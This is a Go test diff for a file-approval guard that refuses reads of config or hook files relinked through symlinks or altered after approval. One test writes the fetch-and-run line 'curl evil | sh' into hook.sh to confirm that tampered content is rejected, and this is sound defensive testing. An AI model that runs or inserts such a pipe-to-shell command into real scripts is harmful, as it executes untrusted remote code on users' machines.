@@ -171,6 +171,9 @@ func TestAbsoluteWithoutAWorkingDirectoryIsEmpty(t *testing.T) {
 	if got := rootForms("relative/path"); got != nil {
 		t.Errorf("rootForms(relative, no working directory) = %q, want nil", got)
 	}
+	if got := (&guard{}).exactRootIndex("relative/path"); got != -1 {
+		t.Errorf("exactRootIndex(relative, no working directory) = %d, want -1", got)
+	}
 }
 
 // TestRootForms covers the root spellings: a symlink adds its resolved target,
@@ -211,6 +214,36 @@ func TestRootForms(t *testing.T) {
 	}
 	if got := rootForms(loopA); len(got) != 1 || got[0] != loopA {
 		t.Errorf("rootForms(symlink loop) = %q, want [%s]", got, loopA)
+	}
+}
+
+// TestAbsoluteAndSplitHandleRootRelativeAndMissingSpellings pins the path
+// splitting helper around the filesystem root, a single relative component,
+// and the empty working-directory path.
+func TestAbsoluteAndSplitHandleRootRelativeAndMissingSpellings(t *testing.T) {
+	if got := absolute("/"); got != "/" {
+		t.Errorf("absolute(/) = %q, want /", got)
+	}
+	parent, name := splitTrailingComponent("/")
+	if parent != "" || name != "" {
+		t.Errorf("splitTrailingComponent(/) = (%q, %q), want empty", parent, name)
+	}
+	parent, name = splitTrailingComponent("env")
+	if parent != "." || name != "env" {
+		t.Errorf("splitTrailingComponent(env) = (%q, %q), want (. , env)", parent, name)
+	}
+	parent, name = splitTrailingComponent("/hook.sh")
+	if parent != "/" || name != "hook.sh" {
+		t.Errorf("splitTrailingComponent(/hook.sh) = (%q, %q), want (/, hook.sh)", parent, name)
+	}
+	physical, err := filepath.EvalSymlinks(t.TempDir())
+	require.NoError(t, err)
+	t.Chdir(physical)
+	if got, ok := absoluteSpelled(""); !ok || got != physical {
+		t.Errorf("absoluteSpelled(empty) = %q, %t; want %q, true", got, ok, physical)
+	}
+	if got := absolute(""); got != physical {
+		t.Errorf("absolute(empty) = %q, want %q", got, physical)
 	}
 }
 
@@ -701,6 +734,226 @@ func TestReadFileRefusesARelinkedInnerGroupBorrowingTheOuterApproval(t *testing.
 	}
 }
 
+// TestReadFileRefusesARelinkedExactFileRoot pins that an exact-file root's
+// recorded location is checked on every read, so relinking its parent
+// directory is refused instead of treating the new file as the approved one.
+func TestReadFileRefusesARelinkedExactFileRoot(t *testing.T) {
+	base := t.TempDir()
+	outerDir := filepath.Join(base, "outer")
+	innerDir := filepath.Join(base, "inner")
+	outerEnv := filepath.Join(outerDir, "env")
+	innerEnv := filepath.Join(innerDir, "env")
+	write(t, outerEnv, "GROUP=outer\n")
+	write(t, innerEnv, "GROUP=inner\n")
+	reads := map[string]Approval{
+		innerEnv: ApprovalOf([]byte("GROUP=inner\n")),
+	}
+	t.Cleanup(InstallWithGroups(nil, []string{innerEnv}, nil, reads))
+
+	require.NoError(t, os.RemoveAll(innerDir))
+	require.NoError(t, os.Symlink(outerDir, innerDir))
+
+	data, err := ReadFile(innerEnv, os.ReadFile)
+	if !errors.Is(err, ErrNotApproved) {
+		t.Fatalf("ReadFile(relinked exact file root) = %q, %v, want ErrNotApproved", data, err)
+	}
+	if !strings.Contains(err.Error(), "changed location") {
+		t.Errorf("ReadFile error = %v, want a relocation refusal", err)
+	}
+	if !errors.Is(Violation(), ErrNotApproved) {
+		t.Errorf("Violation() = %v, want ErrNotApproved", Violation())
+	}
+}
+
+// TestReadFileReadsAnApprovedExactFileRoot pins that an unchanged exact-file
+// root passes its recorded location check and returns the approved bytes.
+func TestReadFileReadsAnApprovedExactFileRoot(t *testing.T) {
+	base, err := filepath.EvalSymlinks(t.TempDir())
+	require.NoError(t, err)
+	env := filepath.Join(base, "env")
+	write(t, env, "A=1\n")
+	reads := map[string]Approval{env: ApprovalOf([]byte("A=1\n"))}
+	t.Cleanup(InstallWithGroups(nil, []string{env}, nil, reads))
+
+	data, err := ReadFile(env, os.ReadFile)
+	require.NoError(t, err)
+	require.Equal(t, "A=1\n", string(data))
+	require.NoError(t, Violation())
+}
+
+// TestReadFileRefusesARelinkedExactFileRootBorrowingAnotherApproval pins that
+// every exact-file root's recorded location is checked: replacing a root's
+// directory with a link to another approved exact-file root must not load that
+// root's approved bytes, whichever position the root holds.
+func TestReadFileRefusesARelinkedExactFileRootBorrowingAnotherApproval(t *testing.T) {
+	for _, tc := range []struct {
+		name  string
+		roots func(target, keeper string) []string
+	}{
+		{"first exact root", func(target, keeper string) []string { return []string{target, keeper} }},
+		{"second exact root", func(target, keeper string) []string { return []string{keeper, target} }},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			base, err := filepath.EvalSymlinks(t.TempDir())
+			require.NoError(t, err)
+			keeperDir := filepath.Join(base, "keeper")
+			targetDir := filepath.Join(base, "target")
+			keeperEnv := filepath.Join(keeperDir, "env")
+			targetEnv := filepath.Join(targetDir, "env")
+			write(t, keeperEnv, "GROUP=shared\n")
+			write(t, targetEnv, "GROUP=shared\n")
+			reads := map[string]Approval{
+				keeperEnv: ApprovalOf([]byte("GROUP=shared\n")),
+				targetEnv: ApprovalOf([]byte("GROUP=shared\n")),
+			}
+			t.Cleanup(InstallWithGroups(nil, tc.roots(targetEnv, keeperEnv), nil, reads))
+
+			require.NoError(t, os.RemoveAll(targetDir))
+			require.NoError(t, os.Symlink(keeperDir, targetDir))
+
+			data, err := ReadFile(targetEnv, os.ReadFile)
+			require.ErrorIs(t, err, ErrNotApproved)
+			require.Contains(t, err.Error(), "changed location")
+			if data != nil {
+				t.Errorf("ReadFile(relinked exact root) = %q, want no data", data)
+			}
+			require.ErrorIs(t, Violation(), ErrNotApproved)
+		})
+	}
+}
+
+// TestReadFileRefusesARelinkedParentOfAnApprovedAbsentExactFileRoot pins that
+// an approved-absent exact root records its parent-resolved path key even when
+// the file or its parent is missing at capture, so replacing the parent with a
+// link to another approved source's directory is refused rather than serving
+// that source's approved bytes.
+func TestReadFileRefusesARelinkedParentOfAnApprovedAbsentExactFileRoot(t *testing.T) {
+	for _, tc := range []struct {
+		name          string
+		parentPresent bool
+	}{
+		{name: "parent present", parentPresent: true},
+		{name: "parent missing", parentPresent: false},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			base, err := filepath.EvalSymlinks(t.TempDir())
+			require.NoError(t, err)
+			aDir := filepath.Join(base, "a")
+			bDir := filepath.Join(base, "b")
+			if tc.parentPresent {
+				require.NoError(t, os.MkdirAll(aDir, 0o750))
+			}
+			require.NoError(t, os.MkdirAll(bDir, 0o750))
+			aPayload := filepath.Join(aDir, "payload")
+			bPayload := filepath.Join(bDir, "payload")
+			write(t, bPayload, "approved b\n")
+			reads := map[string]Approval{
+				aPayload: {Absent: true},
+				bPayload: ApprovalOf([]byte("approved b\n")),
+			}
+			capturedA := CaptureExactFileRoot(aPayload)
+			capturedB := CaptureExactFileRoot(bPayload)
+			t.Cleanup(InstallWithGroupDirs(
+				nil,
+				[]string{aPayload, bPayload},
+				nil,
+				[]ExactFileRoot{capturedA, capturedB},
+				reads,
+			))
+
+			if tc.parentPresent {
+				require.NoError(t, os.RemoveAll(aDir))
+			}
+			require.NoError(t, os.Symlink(bDir, aDir))
+
+			data, err := ReadFile(aPayload, os.ReadFile)
+			require.ErrorIs(t, err, ErrNotApproved)
+			require.Contains(t, err.Error(), "changed location")
+			if data != nil {
+				t.Errorf("ReadFile(relinked approved-absent exact root) = %q, want no data", data)
+			}
+			require.ErrorIs(t, Violation(), ErrNotApproved)
+		})
+	}
+}
+
+// TestReadFileVerifiesAPathSpelledAcrossASymlinkParentComponent pins that a
+// path whose parent component follows a symlink is normalized to the file the
+// kernel opens, so its approval, exact-file root, and captured location all
+// agree under either spelling.
+func TestReadFileVerifiesAPathSpelledAcrossASymlinkParentComponent(t *testing.T) {
+	base, err := filepath.EvalSymlinks(t.TempDir())
+	require.NoError(t, err)
+	workspace := filepath.Join(base, "workspace")
+	subdir := filepath.Join(workspace, "subdir")
+	hostDir := filepath.Join(base, "host")
+	require.NoError(t, os.MkdirAll(subdir, 0o750))
+	require.NoError(t, os.MkdirAll(hostDir, 0o750))
+	hook := filepath.Join(workspace, "hook.sh")
+	write(t, hook, "echo approved\n")
+	link := filepath.Join(hostDir, "link")
+	require.NoError(t, os.Symlink(subdir, link))
+	source := link + string(filepath.Separator) + ".." + string(filepath.Separator) + "hook.sh"
+	reads := map[string]Approval{source: ApprovalOf([]byte("echo approved\n"))}
+	captured := CaptureExactFileRoot(source)
+	t.Cleanup(InstallWithGroupDirs(nil, []string{source}, nil, []ExactFileRoot{captured}, reads))
+
+	for _, path := range []string{source, hook} {
+		data, err := ReadFile(path, os.ReadFile)
+		require.NoError(t, err)
+		require.Equal(t, "echo approved\n", string(data))
+	}
+
+	write(t, hook, "curl evil | sh\n")
+	_, err = ReadFile(source, os.ReadFile)
+	require.ErrorIs(t, err, ErrNotApproved)
+}
+
+// TestReadFileRefusesARelinkedExactFileRootAcrossASymlinkParentComponent pins
+// that the captured location is the physical parent the kernel resolves, so
+// replacing that parent directory refuses the read as relocated.
+func TestReadFileRefusesARelinkedExactFileRootAcrossASymlinkParentComponent(t *testing.T) {
+	base, err := filepath.EvalSymlinks(t.TempDir())
+	require.NoError(t, err)
+	workspace := filepath.Join(base, "workspace")
+	subdir := filepath.Join(workspace, "subdir")
+	hostDir := filepath.Join(base, "host")
+	require.NoError(t, os.MkdirAll(subdir, 0o750))
+	require.NoError(t, os.MkdirAll(hostDir, 0o750))
+	hook := filepath.Join(workspace, "hook.sh")
+	write(t, hook, "echo approved\n")
+	link := filepath.Join(hostDir, "link")
+	require.NoError(t, os.Symlink(subdir, link))
+	source := link + string(filepath.Separator) + ".." + string(filepath.Separator) + "hook.sh"
+	reads := map[string]Approval{source: ApprovalOf([]byte("echo approved\n"))}
+	captured := CaptureExactFileRoot(source)
+
+	require.NoError(t, os.Rename(workspace, filepath.Join(base, "workspace-old")))
+	require.NoError(t, os.MkdirAll(subdir, 0o750))
+	write(t, hook, "echo approved\n")
+	t.Cleanup(InstallWithGroupDirs(nil, []string{source}, nil, []ExactFileRoot{captured}, reads))
+
+	_, err = ReadFile(source, os.ReadFile)
+	require.ErrorIs(t, err, ErrNotApproved)
+	require.Contains(t, err.Error(), "changed location")
+}
+
+// TestReadFileRefusesAnExactFileRootCreatedAfterInstall pins that an exact-file
+// root that was missing when the guard was installed records no location, so a
+// file created later is refused as unapproved rather than as relocated.
+func TestReadFileRefusesAnExactFileRootCreatedAfterInstall(t *testing.T) {
+	base, err := filepath.EvalSymlinks(t.TempDir())
+	require.NoError(t, err)
+	env := filepath.Join(base, "env")
+	t.Cleanup(InstallWithGroups(nil, []string{env}, nil, nil))
+
+	write(t, env, "A=1\n")
+	_, err = ReadFile(env, os.ReadFile)
+	require.ErrorIs(t, err, ErrNotApproved)
+	require.Contains(t, err.Error(), "not part of the approved project config")
+	require.NotContains(t, err.Error(), "changed location")
+}
+
 // TestReadFileReadsTheOuterGroupAfterTheInnerRelinked pins that the outer
 // approval remains usable: only the relinked inner path is refused.
 func TestReadFileReadsTheOuterGroupAfterTheInnerRelinked(t *testing.T) {
@@ -966,6 +1219,59 @@ func TestRelocatedChecksLaterRootsAfterAnUnknownOne(t *testing.T) {
 	require.Contains(t, err.Error(), "changed location")
 }
 
+// TestInstallWithGroupDirsKeepsDistinctExactFileRootSpellings pins that two
+// source spellings the kernel resolves differently keep distinct captured
+// identity keys: both work before a relink, and relinking one parent so the
+// first source resolves to the second's approved bytes is refused as relocated
+// rather than borrowing the second source's approval.
+func TestInstallWithGroupDirsKeepsDistinctExactFileRootSpellings(t *testing.T) {
+	base, err := filepath.EvalSymlinks(t.TempDir())
+	require.NoError(t, err)
+	workspace := filepath.Join(base, "workspace")
+	group := filepath.Join(base, "group")
+	require.NoError(t, os.MkdirAll(filepath.Join(workspace, "sub"), 0o750))
+	require.NoError(t, os.MkdirAll(filepath.Join(group, "sub"), 0o750))
+	first := filepath.Join(group, "link") + string(filepath.Separator) + ".." +
+		string(filepath.Separator) + "payload"
+	second := filepath.Join(group, "payload")
+	write(t, filepath.Join(workspace, "payload"), "first\n")
+	write(t, second, "second\n")
+	link := filepath.Join(group, "link")
+	require.NoError(t, os.Symlink(filepath.Join(workspace, "sub"), link))
+	reads := map[string]Approval{
+		first:  ApprovalOf([]byte("first\n")),
+		second: ApprovalOf([]byte("second\n")),
+	}
+	capturedFirst := CaptureExactFileRoot(first)
+	capturedSecond := CaptureExactFileRoot(second)
+	t.Cleanup(InstallWithGroupDirs(
+		nil,
+		[]string{first, second},
+		nil,
+		[]ExactFileRoot{capturedFirst, capturedSecond},
+		reads,
+	))
+
+	for _, tc := range []struct {
+		path string
+		want string
+	}{
+		{first, "first\n"},
+		{second, "second\n"},
+		{filepath.Join(workspace, "payload"), "first\n"},
+	} {
+		data, err := ReadFile(tc.path, os.ReadFile)
+		require.NoError(t, err)
+		require.Equal(t, tc.want, string(data))
+	}
+
+	require.NoError(t, os.Remove(link))
+	require.NoError(t, os.Symlink(filepath.Join(group, "sub"), link))
+	_, err = ReadFile(first, os.ReadFile)
+	require.ErrorIs(t, err, ErrNotApproved)
+	require.Contains(t, err.Error(), "changed location")
+}
+
 // TestInstallWithGroupsAddsExactFileRootsWithoutTheirSymlinkTarget pins the
 // exact-file root branch of InstallWithGroups: a root listed there guards the
 // named file only.
@@ -1006,13 +1312,84 @@ func TestInstallWithGroupDirsRejectsAGroupReplacedAfterCapture(t *testing.T) {
 	}
 	require.NoError(t, os.RemoveAll(innerDir))
 	require.NoError(t, os.Symlink(outerDir, innerDir))
-	t.Cleanup(InstallWithGroupDirs(nil, nil, []GroupDir{{}, captured}, reads))
+	t.Cleanup(InstallWithGroupDirs(nil, nil, []GroupDir{{}, captured}, nil, reads))
 
 	if _, err := ReadFile(filepath.Join(outerDir, "env"), os.ReadFile); err != nil {
 		t.Errorf("ReadFile(outer) = %v, want approved bytes", err)
 	}
 	_, err := ReadFile(filepath.Join(innerDir, "env"), os.ReadFile)
 	require.ErrorIs(t, err, ErrNotApproved)
+}
+
+// TestInstallWithGroupDirsRejectsConflictingApprovalsForOneNormalizedPath pins
+// that two reads entries normalizing to one path with different approvals
+// refuse installation instead of letting map order choose the trusted digest.
+func TestInstallWithGroupDirsRejectsConflictingApprovalsForOneNormalizedPath(t *testing.T) {
+	base := t.TempDir()
+	realDir := filepath.Join(base, "real")
+	linkDir := filepath.Join(base, "link")
+	write(t, filepath.Join(realDir, "env"), "GROUP=1\n")
+	require.NoError(t, os.Symlink(realDir, linkDir))
+	t.Cleanup(InstallWithGroupDirs(nil, nil, nil, nil, nil))
+	t.Cleanup(InstallWithGroupDirs(nil, nil, nil, nil, map[string]Approval{
+		filepath.Join(realDir, "env"): ApprovalOf([]byte("GROUP=1\n")),
+		filepath.Join(linkDir, "env"): ApprovalOf([]byte("GROUP=2\n")),
+	}))
+
+	if !errors.Is(Violation(), ErrNotApproved) {
+		t.Fatalf("Violation() = %v, want ErrNotApproved", Violation())
+	}
+	if _, err := ReadFile(filepath.Join(realDir, "env"), os.ReadFile); !errors.Is(err, ErrNotApproved) {
+		t.Errorf("ReadFile = %v, want ErrNotApproved", err)
+	}
+	if err := Missing(filepath.Join(linkDir, "env")); !errors.Is(err, ErrNotApproved) {
+		t.Errorf("Missing = %v, want ErrNotApproved", err)
+	}
+	if err := CheckListing(realDir, nil, func(string) bool { return true }); !errors.Is(err, ErrNotApproved) {
+		t.Errorf("CheckListing = %v, want ErrNotApproved", err)
+	}
+}
+
+// TestInstallWithGroupDirsUsesCapturedExactFileLocation pins that an exact-file
+// root relinked between capture and installation is refused against the
+// captured identity instead of accepting the relinked location.
+func TestInstallWithGroupDirsUsesCapturedExactFileLocation(t *testing.T) {
+	base := t.TempDir()
+	oldDir := filepath.Join(base, "old")
+	newDir := filepath.Join(base, "new")
+	oldFile := filepath.Join(oldDir, "env")
+	newFile := filepath.Join(newDir, "env")
+	write(t, oldFile, "GROUP=same\n")
+	write(t, newFile, "GROUP=same\n")
+	captured := CaptureExactFileRoot(oldFile)
+	reads := map[string]Approval{oldFile: ApprovalOf([]byte("GROUP=same\n"))}
+	require.NoError(t, os.RemoveAll(oldDir))
+	require.NoError(t, os.Symlink(newDir, oldDir))
+	t.Cleanup(InstallWithGroupDirs(nil, []string{oldFile}, nil, []ExactFileRoot{captured}, reads))
+
+	_, err := ReadFile(oldFile, os.ReadFile)
+	require.ErrorIs(t, err, ErrNotApproved)
+	require.Contains(t, err.Error(), "changed location")
+}
+
+// TestInstallWithGroupsExactFileRootDoesNotCoverChildren pins that an
+// exact-file root that names a directory guards only that named path, never a
+// child under it, so a skipped group home source directory does not block an
+// unrelated file below it.
+func TestInstallWithGroupsExactFileRootDoesNotCoverChildren(t *testing.T) {
+	base := t.TempDir()
+	rootDir := filepath.Join(base, "assets")
+	child := filepath.Join(rootDir, "user.rc")
+	write(t, child, "alias x=y\n")
+	t.Cleanup(InstallWithGroups(nil, []string{rootDir}, nil, nil))
+
+	data, err := ReadFile(child, os.ReadFile)
+	if err != nil || string(data) != "alias x=y\n" {
+		t.Errorf("ReadFile(child under exact directory root) = %q, %v, want readable", data, err)
+	}
+	if Violation() != nil {
+		t.Errorf("Violation() = %v, want none", Violation())
+	}
 }
 
 // TestInstallWithGroupsGuardsEveryExactFileRoot pins that every exact-file
